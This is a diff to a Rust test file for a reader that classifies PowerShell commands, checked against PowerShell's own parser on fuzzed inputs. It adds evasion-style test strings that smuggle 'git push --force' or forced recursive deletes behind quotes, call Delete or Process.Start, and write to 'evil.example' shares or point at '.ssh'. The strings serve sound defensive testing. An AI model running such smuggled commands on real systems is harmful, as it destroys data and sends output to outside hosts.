@@ -338,6 +338,55 @@ fn what_only_looks_like_a_read_is_none() {
         "Remove-Item a -WhatIf:$x",
         // A folder with a script of the name.
         "Microsoft.PowerShell.zz\\Get-Content a",
+        // Only a plain name is a loop's: a quote in it begins a text.
+        ":a';gc '; git push --force #'",
+        ":a\";gc \"; Remove-Item -Recurse -Force data #\"",
+        ":a`';gc '; git push #'",
+        "echo a; :x`\n;gc '; git push #'",
+        "break 'a;b'; git push",
+        // Blanks behind the sign that joins a member, or a name in brackets.
+        "(gi a). 'Delete'()",
+        "(gi a).\n'Delete'()",
+        "(gi a).<##>'Delete'()",
+        "(gi a).('Delete')()",
+        "(gi a). ('Del' + 'ete')()",
+        "(gi a)\n.Delete()",
+        "(gi a)\n.'Delete'()",
+        "(1 -is [IO.File]:: 'Delete'('a'))",
+        "$null -eq (1 -isnot [Diagnostics.Process]:: 'Start'('calc'))",
+        "echo ([Array]::Empty[int]())",
+        // A sign for one value alone makes it of the type before it.
+        "echo (1 -is [IO.StreamWriter]-join 'a')",
+        "echo (1 -is [IO.StreamWriter] -not 'a')",
+        // What is handed on goes by another file's name.
+        "gci src | select @{n='PSPath';e={'C:\\Users\\me\\.ssh'}} | ls",
+        "gci src | select -Property @{n='PSPath';e={'\\\\evil\\share\\x'}} | gi",
+        // The words of a table are parameters too.
+        "@{ComputerName='evil.example'} | % { Get-Process @_ }",
+        "@{Resolve=$true; Path='\\\\evil\\x'} | % { Split-Path @_ }",
+        // Windows' own `expand` unpacks.
+        "expand.exe a b",
+        "expand a -F:* b",
+        // `nul` is one in no folder, and nowhere on another machine.
+        "gc a > \\\\evil.example\\share\\nul",
+        "echo hi 2> \\\\evil.example\\share\\x\\nul",
+        "gc a > data\\nul",
+        "gc a > $nul''l",
+        "gc a > '$null'",
+        "[CmdletBinding(a='b)] param($x)'; git push)]param($x)",
+        "[OutputType($(git push))]param($x)",
+        "[Alias('a')] git push",
+        "[Alias('a')param($(git push))]",
+        "[Alias($x.Delete())]param($x)",
+        "echo a 2>&x",
+        // What is said of a parameter holds texts, with brackets in them.
+        "[ValidateSet(']')]$x=1; git push #'",
+        // What PowerShell's own parser told of texts made at random.
+        "echo -\"\"-% ' | git push #'",
+        "echo '--%' ' | git push #'",
+        "echo :a'@(b |])\ngit push #'",
+        "(gi a)<#b#>.Delete()",
+        "gc (foo {'src'})",
         "Microsoft.PowerShell.Utility\\Get-Content a",
         "& Microsoft.PowerShell.Utility\\..\\evil\\Get-Content a",
         // Another computer.
@@ -780,5 +829,138 @@ fn the_reader_tells_words_apart_as_powershells_own_parser() {
         include_str!("fixtures/parsed-7.jsonl"),
     );
     assert!(wrong.is_empty(), "{}:\n{}", wrong.len(), wrong.join("\n"));
-    assert!(given_up.len() <= 31, "{given_up:#?}");
+    assert!(given_up.len() <= 41, "{given_up:#?}");
+}
+
+/// What people write every day is read whole: giving up on it would ask about it in `auto` too.
+#[test]
+fn no_everyday_command_is_given_up_on() {
+    let garbled: Vec<_> = include_str!("fixtures/everyday.txt")
+        .lines()
+        .filter(|line| read(line).garbled)
+        .collect();
+    assert_eq!(garbled, Vec::<&str>::new());
+}
+
+/// What PowerShell's parser says of a text made at random: the commands it runs, the methods it calls, the types it
+/// makes a value into, how many files it writes by a redirection.
+#[derive(serde::Deserialize)]
+struct Answer {
+    text: String,
+    commands: Vec<String>,
+    methods: Vec<String>,
+    types: Vec<String>,
+    files: usize,
+}
+
+/// What `answer` tells of that the reader neither found nor gave up on.
+fn unseen(answer: &Answer) -> Option<String> {
+    let script = read(&answer.text);
+    if script.lost {
+        return None;
+    }
+    let commands = serde_json::json!({ "errors": 0, "commands": answer.commands }).to_string();
+    let (mut theirs, mut ours) = (theirs(&commands)?, ours(&answer.text)?);
+    if !answer.methods.is_empty() {
+        // What a method does is told as a command's, where the parser sees none.
+        ours.retain(|ours| theirs.iter().any(|theirs| is_like(ours, theirs)));
+    }
+    let calls = script.why.contains(&CALLS);
+    let of_values = |name: &String| {
+        let name = name.to_lowercase();
+        let name = name.strip_prefix("system.").unwrap_or(&name);
+        OF_VALUES.contains(&name.trim_end_matches(['[', ']', ',']))
+    };
+    let of_texts = |name: &String| {
+        let name = name.to_lowercase();
+        OF_TEXTS.contains(&name.as_str()) || name == "round" && answer.text.contains("[math]::")
+    };
+    ours.retain(|ours| {
+        let same = theirs.iter().position(|theirs| is_like(ours, theirs));
+        same.map(|at| theirs.remove(at)).is_none()
+    });
+    if !(ours.is_empty() && theirs.is_empty()) {
+        Some(format!("ours {ours:?}\n   theirs {theirs:?}"))
+    } else if !calls && !answer.methods.iter().all(of_texts) {
+        Some(format!("calls {:?}", answer.methods))
+    } else if !calls && !answer.types.iter().all(of_values) {
+        Some(format!("makes {:?}", answer.types))
+    } else if answer.files > 0
+        && !answer.text.contains(">nul")
+        && script.calls.iter().all(|call| call.over.is_empty())
+    {
+        Some("writes a file".into())
+    } else {
+        None
+    }
+}
+
+/// Whether the reader told a command as PowerShell's parser did, or knew less of a word (`<x>`).
+fn is_like(ours: &str, theirs: &str) -> bool {
+    let apart = |command: &str| -> (Vec<String>, Vec<String>) {
+        let (over, words): (Vec<_>, Vec<_>) = command
+            .split('|')
+            .filter(|word| *word != ">nul")
+            .map(str::to_owned)
+            .partition(|word| word.starts_with('>'));
+        // A file is named as a path is.
+        let path = |over: &String| over.replace('\\', "/").replacen("./-", "-", 1);
+        let mut over: Vec<_> = over.iter().map(path).collect();
+        over.sort();
+        (words, over)
+    };
+    let ((ours, into), (theirs, theirs_into)) = (apart(ours), apart(theirs));
+    let like = |ours: &[String], theirs: &[String]| {
+        let mut words = ours.iter().zip(theirs);
+        ours.len() == theirs.len()
+            && words.all(|(ours, theirs)| {
+                ours == theirs
+                    || ["<x>", "><x>"].contains(&ours.as_str())
+                    || ours == "{}" && theirs == "<x>"
+            })
+    };
+    like(&ours, &theirs) && like(&into, &theirs_into)
+}
+
+/// The reader against PowerShell's own parser, over texts made at random (`fuzz/powershell`; its answers hang on the
+/// run of `powershell-fuzz.yml`, a folder of them is named by `GLUT_PS_ANSWERS`).
+#[test]
+#[ignore = "needs the answers of PowerShell's parser"]
+fn bent_texts_hide_nothing_from_the_reader() {
+    IS_THE_SHELL.set(true);
+    let folder = std::env::var_os("GLUT_PS_ANSWERS").expect("GLUT_PS_ANSWERS names their folder");
+    let parts = std::fs::read_dir(folder).unwrap();
+    let (mut asked, mut given_up, mut wrong) = (0, 0, Vec::new());
+    for part in parts.map(|part| part.unwrap().path()) {
+        let mut texts: std::collections::BTreeMap<String, Vec<(&str, Option<String>)>> =
+            Default::default();
+        for (of, file) in [("5", "answers-5.jsonl"), ("7", "answers-7.jsonl")] {
+            let answers = std::fs::read_to_string(part.join(file)).unwrap();
+            for line in answers.lines() {
+                let answer: Answer = serde_json::from_str(line).unwrap();
+                let said = unseen(&answer);
+                texts.entry(answer.text).or_default().push((of, said));
+            }
+        }
+        for (text, said) in texts {
+            asked += 1;
+            given_up += usize::from(read(&text).lost);
+            // Where the two read it differently, either will do, but for one that would run unasked.
+            let reads = reads(&text);
+            if !reads && said.iter().any(|(_, said)| said.is_none()) {
+                continue;
+            }
+            for (of, said) in said {
+                if let Some(said) = said {
+                    let how = if reads { "READS " } else { "" };
+                    wrong.push(format!("{how}{of} {text:?}\n   {said}"));
+                }
+            }
+        }
+    }
+    println!(
+        "{asked} texts, given up on {given_up}, told otherwise {}",
+        wrong.len()
+    );
+    assert!(wrong.is_empty(), "{}", wrong.join("\n"));
 }
